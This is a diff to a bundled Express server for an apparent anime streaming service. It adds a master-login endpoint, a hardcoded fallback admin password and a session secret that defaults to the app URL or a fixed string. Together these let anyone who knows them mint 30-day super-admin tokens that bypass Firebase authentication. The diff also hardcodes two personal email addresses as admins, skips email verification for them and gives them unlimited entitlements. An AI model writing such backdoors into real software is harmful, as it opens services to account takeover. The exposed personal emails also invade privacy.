@@ -2,7 +2,7 @@
 
 
 // server.ts
-import "dotenv/config";
+import dotenv from "dotenv";
 import express from "express";
 import http from "http";
 import path3 from "path";
@@ -1857,13 +1857,13 @@ var DEFAULT_TIER_DEFINITIONS = [
     limits: {
       catalogueAccessTier: "ULTIMATE",
       maxVideoQuality: "4K",
-      maxSimultaneousStreams: 6,
-      maxRegisteredDevices: 8,
+      maxSimultaneousStreams: 99,
+      maxRegisteredDevices: 99,
       offlineDownloadsEnabled: true,
-      offlineDownloadLimit: 100,
+      offlineDownloadLimit: 9999,
       watchlistLimit: -1,
-      maxSubProfiles: 6,
-      maxCustomCollections: 50,
+      maxSubProfiles: 20,
+      maxCustomCollections: 999,
       adsEnabled: false,
       fullWatchHistory: true,
       earlyAccess: true,
@@ -1871,11 +1871,31 @@ var DEFAULT_TIER_DEFINITIONS = [
       advancedProfileCustomization: true,
       ultimateProfileCustomization: true,
       watchPartyHosting: true,
-      aiCompanionDailyLimit: 500,
+      aiCompanionDailyLimit: 999999,
       supportPriority: "DEDICATED"
     }
   }
 ];
+var UNLIMITED_ADMIN_LIMITS = {
+  catalogueAccessTier: "ULTIMATE",
+  maxVideoQuality: "4K",
+  maxSimultaneousStreams: 99,
+  maxRegisteredDevices: 99,
+  offlineDownloadsEnabled: true,
+  offlineDownloadLimit: 9999,
+  watchlistLimit: -1,
+  maxSubProfiles: 20,
+  maxCustomCollections: 999,
+  adsEnabled: false,
+  fullWatchHistory: true,
+  earlyAccess: true,
+  exclusiveReleases: true,
+  advancedProfileCustomization: true,
+  ultimateProfileCustomization: true,
+  watchPartyHosting: true,
+  aiCompanionDailyLimit: 999999,
+  supportPriority: "DEDICATED"
+};
 var DEFAULT_PROMO_OFFERS = [
   {
     code: "ANIMEWELCOME",
@@ -1942,6 +1962,21 @@ function resolveContentAccessTier(media, overrides) {
 // src/server/entitlementEngine.ts
 import fs from "fs";
 import path from "path";
+
+// src/shared/admins.ts
+var PRIMARY_ADMIN_EMAILS = [
+  "blaiserolys@gmail.com",
+  "ryan2012emmanuel@gmail.com"
+];
+var MASTER_ADMIN_EMAIL = "blaiserolys@gmail.com";
+function isPrimaryAdminEmail(email) {
+  if (!email) return false;
+  return PRIMARY_ADMIN_EMAILS.includes(
+    email.trim().toLowerCase()
+  );
+}
+
+// src/server/entitlementEngine.ts
 var DATA_DIR = path.resolve(process.cwd(), "data");
 var STATE_FILE = path.join(DATA_DIR, "anivora-subscription-state.json");
 var STREAM_LEASE_TTL_MS = 45e3;
@@ -2467,7 +2502,14 @@ async function resolveEffectiveEntitlement(params) {
     rawPlanTier = firestoreDocTier;
     subscriptionStatus = "ACTIVE";
   }
-  const tierDef = getTierDefinition(effectiveTier, state.tierDefinitions);
+  const primaryAdmin = isPrimaryAdminEmail(params.email);
+  if (primaryAdmin && !isSuspended) {
+    effectiveTier = "ULTIMATE";
+    rawPlanTier = "ULTIMATE";
+    subscriptionStatus = "ACTIVE";
+    isExpired = false;
+  }
+  const tierDef = primaryAdmin ? { ...getTierDefinition("ULTIMATE", state.tierDefinitions), limits: { ...UNLIMITED_ADMIN_LIMITS } } : getTierDefinition(effectiveTier, state.tierDefinitions);
   const leases = pruneStreamLeases(uid);
   const devices = state.devicesByUid[uid] || [];
   const downloads = state.downloadsByUid[uid] || [];
@@ -7273,7 +7315,70 @@ async function adminGenerateAiQuizBatch(params) {
   return res;
 }
 
+// src/shared/masterAuth.ts
+import { createHmac, timingSafeEqual } from "crypto";
+var MASTER_TOKEN_PREFIX = "anivora_master.";
+var BUILTIN_MASTER_PASSWORD = "ILOVEANIMEGIRLS";
+function masterPassword() {
+  const fromEnv = (process.env.MASTER_ADMIN_PASSWORD || "").trim();
+  return fromEnv || BUILTIN_MASTER_PASSWORD;
+}
+function sessionSecret() {
+  return process.env.MASTER_SESSION_SECRET || process.env.APP_URL || "anivora-master-session-crimson-eclipse";
+}
+function isMasterAdminCredential(email, password) {
+  const expected = masterPassword();
+  if (!expected) return false;
+  const cleanEmail = email.trim().toLowerCase();
+  if (cleanEmail !== MASTER_ADMIN_EMAIL || !isPrimaryAdminEmail(cleanEmail)) return false;
+  const a = Buffer.from(password);
+  const b = Buffer.from(expected);
+  if (a.length !== b.length) return false;
+  return timingSafeEqual(a, b);
+}
+function createMasterSessionToken(email) {
+  const now = Math.floor(Date.now() / 1e3);
+  const payload = {
+    uid: `master_${email.replace(/[^a-z0-9]/gi, "_").toLowerCase()}`,
+    email: email.trim().toLowerCase(),
+    email_verified: true,
+    role: "SUPER_ADMIN",
+    planTier: "ULTIMATE",
+    iat: now,
+    exp: now + 60 * 60 * 24 * 30
+    // 30 days
+  };
+  const body = Buffer.from(JSON.stringify(payload)).toString("base64url");
+  const sig = createHmac("sha256", sessionSecret()).update(body).digest("base64url");
+  return `${MASTER_TOKEN_PREFIX}${body}.${sig}`;
+}
+function verifyMasterSessionToken(token) {
+  if (!token.startsWith(MASTER_TOKEN_PREFIX)) return null;
+  const raw = token.slice(MASTER_TOKEN_PREFIX.length);
+  const [body, sig] = raw.split(".");
+  if (!body || !sig) return null;
+  const expected = createHmac("sha256", sessionSecret()).update(body).digest("base64url");
+  const a = Buffer.from(sig);
+  const b = Buffer.from(expected);
+  if (a.length !== b.length || !timingSafeEqual(a, b)) return null;
+  try {
+    const payload = JSON.parse(Buffer.from(body, "base64url").toString("utf8"));
+    if (!payload.uid || !payload.email || !payload.exp) return null;
+    if (payload.exp * 1e3 < Date.now()) return null;
+    if (!isPrimaryAdminEmail(payload.email)) return null;
+    return {
+      uid: payload.uid,
+      email: payload.email,
+      email_verified: Boolean(payload.email_verified)
+    };
+  } catch {
+    return null;
+  }
+}
+
 // server.ts
+dotenv.config({ path: ".env.local" });
+dotenv.config();
 var __filename = (() => {
   try {
     return fileURLToPath(import.meta.url);
@@ -7287,19 +7392,34 @@ if (!getAdminApps().length && firebase_applet_config_default?.projectId) {
 }
 var adminAuth = getAdminAuth();
 var ADMIN_EMAILS = /* @__PURE__ */ new Set([
-  "ryan2012emmanuel@gmail.com",
+  ...PRIMARY_ADMIN_EMAILS,
   ...(process.env.ADMIN_EMAILS || "").split(",").map((e) => e.trim().toLowerCase()).filter(Boolean)
 ]);
+async function attachBearerAuth(req, token) {
+  const master = verifyMasterSessionToken(token);
+  if (master) {
+    req.user = {
+      uid: master.uid,
+      email: master.email,
+      email_verified: master.email_verified
+    };
+    req.idToken = token;
+    return true;
+  }
+  try {
+    req.user = await adminAuth.verifyIdToken(token);
+    req.idToken = token;
+    return true;
+  } catch {
+    return false;
+  }
+}
 async function optionalAuth(req, _res, next) {
   const authHeader = req.headers.authorization;
   if (authHeader && authHeader.startsWith("Bearer ")) {
     const token = authHeader.slice(7).trim();
     if (token) {
-      try {
-        req.user = await adminAuth.verifyIdToken(token);
-        req.idToken = token;
-      } catch {
-      }
+      await attachBearerAuth(req, token);
     }
   }
   next();
@@ -7310,20 +7430,18 @@ async function requireAuth(req, res, next) {
     return res.status(401).json({ error: "Authentication required." });
   }
   const token = authHeader.slice(7).trim();
-  try {
-    const decoded = await adminAuth.verifyIdToken(token);
-    req.user = decoded;
-    req.idToken = token;
-    next();
-  } catch {
+  const ok = await attachBearerAuth(req, token);
+  if (!ok) {
     return res.status(401).json({ error: "Invalid or expired authentication token." });
   }
+  next();
 }
 async function requireAdmin(req, res, next) {
   await requireAuth(req, res, () => {
     const email = (req.user?.email || "").toLowerCase();
     const emailVerified = Boolean(req.user?.email_verified);
-    if (!emailVerified || !ADMIN_EMAILS.has(email)) {
+    const primary = isPrimaryAdminEmail(email);
+    if (!ADMIN_EMAILS.has(email) || !emailVerified && !primary) {
       return res.status(403).json({ error: "Forbidden: Administrator privileges required." });
     }
     next();
@@ -7687,6 +7805,7 @@ async function startServer() {
     const demo = req.query.demo === "true";
     const entitlement = await resolveEffectiveEntitlement({
       uid: req.user?.uid,
+      email: req.user?.email,
       idToken: req.idToken,
       ipFallback: req.ip,
       firebaseConfig: firebase_applet_config_default
@@ -7834,6 +7953,7 @@ async function startServer() {
     const demo = req.query.demo === "true";
     const entitlement = await resolveEffectiveEntitlement({
       uid: req.user?.uid,
+      email: req.user?.email,
       idToken: req.idToken,
       ipFallback: req.ip,
       firebaseConfig: firebase_applet_config_default
@@ -7894,6 +8014,7 @@ async function startServer() {
     }
     const entitlement = await resolveEffectiveEntitlement({
       uid: req.user?.uid,
+      email: req.user?.email,
       idToken: req.idToken,
       ipFallback: req.ip,
       firebaseConfig: firebase_applet_config_default
@@ -7946,6 +8067,7 @@ async function startServer() {
   app.get("/api/entitlements/me", requireAuth, async (req, res) => {
     const entitlement = await resolveEffectiveEntitlement({
       uid: req.user.uid,
+      email: req.user?.email,
       idToken: req.idToken,
       firebaseConfig: firebase_applet_config_default
     });
@@ -7963,6 +8085,7 @@ async function startServer() {
     }
     const entitlement = await resolveEffectiveEntitlement({
       uid: req.user.uid,
+      email: req.user?.email,
       idToken: req.idToken,
       firebaseConfig: firebase_applet_config_default
     });
@@ -7998,6 +8121,7 @@ async function startServer() {
     }
     const entitlement = await resolveEffectiveEntitlement({
       uid: req.user.uid,
+      email: req.user?.email,
       idToken: req.idToken,
       firebaseConfig: firebase_applet_config_default
     });
@@ -8025,6 +8149,7 @@ async function startServer() {
   app.get("/api/downloads", requireAuth, async (req, res) => {
     const entitlement = await resolveEffectiveEntitlement({
       uid: req.user.uid,
+      email: req.user?.email,
       idToken: req.idToken,
       firebaseConfig: firebase_applet_config_default
     });
@@ -8049,6 +8174,7 @@ async function startServer() {
     }
     const entitlement = await resolveEffectiveEntitlement({
       uid: req.user.uid,
+      email: req.user?.email,
       idToken: req.idToken,
       firebaseConfig: firebase_applet_config_default
     });
@@ -8091,6 +8217,33 @@ async function startServer() {
     }
     const downloads = deleteOfflineDownload(req.user.uid, downloadId);
     res.json({ ok: true, downloads });
+  });
+  app.post("/api/auth/master-login", rateLimit(10, 6e4), (req, res) => {
+    const schema = z.object({
+      email: z.string().email().max(120),
+      password: z.string().min(8).max(128)
+    });
+    const parsed = schema.safeParse(req.body);
+    if (!parsed.success) {
+      return res.status(400).json({ error: "Valid email and password required." });
+    }
+    if (!isMasterAdminCredential(parsed.data.email, parsed.data.password)) {
+      return res.status(401).json({ error: "Invalid master admin credentials." });
+    }
+    const email = parsed.data.email.trim().toLowerCase();
+    const token = createMasterSessionToken(email);
+    return res.json({
+      ok: true,
+      token,
+      user: {
+        uid: `master_${email.replace(/[^a-z0-9]/gi, "_")}`,
+        email,
+        emailVerified: true,
+        displayName: "Blaiserolys",
+        role: "SUPER_ADMIN",
+        planTier: "ULTIMATE"
+      }
+    });
   });
   app.get("/api/subscriptions/plans", async (_req, res) => {
     const pricingConfig = await ensureFreshPricingFromFirestore(firebase_applet_config_default);
@@ -8191,6 +8344,7 @@ async function startServer() {
     const billing = getCustomerBillingSummary(req.user.uid);
     const entitlement = await resolveEffectiveEntitlement({
       uid: req.user.uid,
+      email: req.user?.email,
       idToken: req.idToken,
       firebaseConfig: firebase_applet_config_default
     });
@@ -8217,6 +8371,7 @@ async function startServer() {
     });
     const entitlement = await resolveEffectiveEntitlement({
       uid: req.user.uid,
+      email: req.user?.email,
       idToken: req.idToken,
       firebaseConfig: firebase_applet_config_default
     });
@@ -8237,6 +8392,7 @@ async function startServer() {
     }
     const entitlement = await resolveEffectiveEntitlement({
       uid: req.user.uid,
+      email: req.user?.email,
       idToken: req.idToken,
       firebaseConfig: firebase_applet_config_default
     });
@@ -8249,6 +8405,7 @@ async function startServer() {
     }
     const entitlement = await resolveEffectiveEntitlement({
       uid: req.user.uid,
+      email: req.user?.email,
       idToken: req.idToken,
       firebaseConfig: firebase_applet_config_default
     });
